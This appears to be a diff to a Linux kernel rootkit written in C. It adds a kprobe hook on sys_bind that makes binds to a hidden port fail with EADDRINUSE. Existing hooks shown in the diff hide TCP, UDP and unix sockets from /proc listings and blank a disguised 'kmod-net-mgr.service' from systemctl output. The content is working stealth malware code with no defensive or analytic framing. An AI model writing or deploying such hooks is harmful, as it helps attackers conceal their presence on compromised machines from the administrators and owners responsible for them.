@@ -1162,12 +1162,60 @@ static int hook_unix_seq_show_kp(struct pt_regs *regs)
     return unix_sock_is_hidden(sk) ? NCH_HIDE_ZERO : 0;
 }
 
+/* P6 phase 7: inet_bind port-guard on the kprobe backend. C-ABI entry
+ * args: fd=di, umymaddr=si, addrlen=dx (x64 and int-0x80 callers reach
+ * the same sys_bind wrapper <4.17, like hiding_stat's stat family).
+ * Decision mirrors nch_inet_bind_common: AF_INET/AF_INET6 + PORT +
+ * port actually held by a hidden socket → -EADDRINUSE (mapped by the
+ * new nch_skip_eaddrinuse gadget), otherwise pass. INT3-safe: the
+ * sockaddr copy runs under pagefault_disable into a per-CPU buffer
+ * (hiding_stat pattern; no GFP_KERNEL alloc), and nch_port_in_use only
+ * takes spin_lock_bh — both non-sleeping. */
+#define NCH_BIND_SA_BUF 128     /* sockaddr_in6 = 28 bytes */
+static DEFINE_PER_CPU(char[NCH_BIND_SA_BUF], nch_bind_pcpu_buf);
+
+static notrace int hook_inet_bind_kp(struct pt_regs *regs)
+{
+    struct sockaddr __user *uaddr = (struct sockaddr __user *)regs->si;
+    int addrlen = (int)regs->dx;
+    char *buf;
+    unsigned short family;
+    unsigned short port;
+
+    if (!uaddr || addrlen < (int)sizeof(unsigned short))
+        return 0;
+
+    buf = this_cpu_ptr(nch_bind_pcpu_buf);
+    pagefault_disable();
+    if (copy_from_user(buf, uaddr, sizeof(struct sockaddr_in6)) != 0) {
+        pagefault_enable();
+        return 0;               /* fault: fail-open */
+    }
+    pagefault_enable();
+
+    family = ((struct sockaddr *)buf)->sa_family;
+    if (family == AF_INET) {
+        if (addrlen < (int)sizeof(struct sockaddr_in))
+            return 0;
+        port = ntohs(((struct sockaddr_in *)buf)->sin_port);
+    } else if (family == AF_INET6) {
+        port = ntohs(((struct sockaddr_in6 *)buf)->sin6_port);
+    } else {
+        return 0;
+    }
+
+    if (port == PORT && nch_port_in_use(PORT))
+        return -EADDRINUSE;
+    return 0;
+}
+
 static struct ftrace_hook hooks[] = {
     HOOK("tcp4_seq_show", hook_tcp4_seq_show_kp, NULL),
     HOOK("tcp6_seq_show", hook_tcp6_seq_show_kp, NULL),
     HOOK("udp4_seq_show", hook_udp4_seq_show_kp, NULL),
     HOOK("udp6_seq_show", hook_udp6_seq_show_kp, NULL),
     HOOK("unix_seq_show", hook_unix_seq_show_kp, NULL),
+    HOOK("sys_bind", hook_inet_bind_kp, NULL),
     /* F15: D-Bus filter — blank kmod-net-mgr.service from systemctl output. */
     KHOOK_KRET("__x64_sys_recvmsg", dbus_recvmsg_entry, dbus_recvmsg_ret,
                sizeof(struct dbus_kret_data)),
